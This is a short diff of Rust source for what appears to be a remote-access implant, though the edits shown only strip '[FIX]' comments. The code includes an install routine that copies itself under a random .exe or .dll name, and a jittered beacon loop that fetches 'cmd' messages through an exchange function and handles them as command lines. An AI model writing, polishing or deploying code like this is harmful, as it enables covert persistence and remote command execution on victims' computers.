@@ -2331,7 +2331,7 @@ fn install() -> Option<PathBuf> {
         rand_str(8)
     );
     #[cfg(windows)]
-    let dst = dir.join(format!("{stem}{}", if is_dll() { ".dll" } else { ".exe" })); // [FIX 3]
+    let dst = dir.join(format!("{stem}{}", if is_dll() { ".dll" } else { ".exe" }));
     #[cfg(not(windows))]
     let dst = dir.join(stem);
 
@@ -2756,7 +2756,7 @@ fn run_loop(regen: bool) -> ! {
         };
     }
 
-    let base = cfg().sleep; // [FIX 1]
+    let base = cfg().sleep;
     let mut nap = if base > 0 { jitter(base, base + base / 2) } else { jitter(30, 60) };
     let mut active = 0u32;
 
@@ -2766,7 +2766,6 @@ fn run_loop(regen: bool) -> ! {
         seq += 1;
         if let Some((kind, p)) = exchange(&z, &agent, t, seq, "cmd", b"", &mut last) {
             if kind == "cmd" {
-                // [FIX 6] keep a lone space (turbo keepalive), strip only newlines
                 let line = String::from_utf8_lossy(&p)
                     .trim_end_matches(&['\r', '\n'][..])
                     .to_string();
@@ -2803,7 +2802,7 @@ fn run_loop(regen: bool) -> ! {
 
 pub fn entry() {
     init_api();
-    load_cfg(); // [FIX 1] before any marker comparison
+    load_cfg();
 
     let argv: Vec<String> = env::args().collect();
     let marker = cfg().marker.clone();
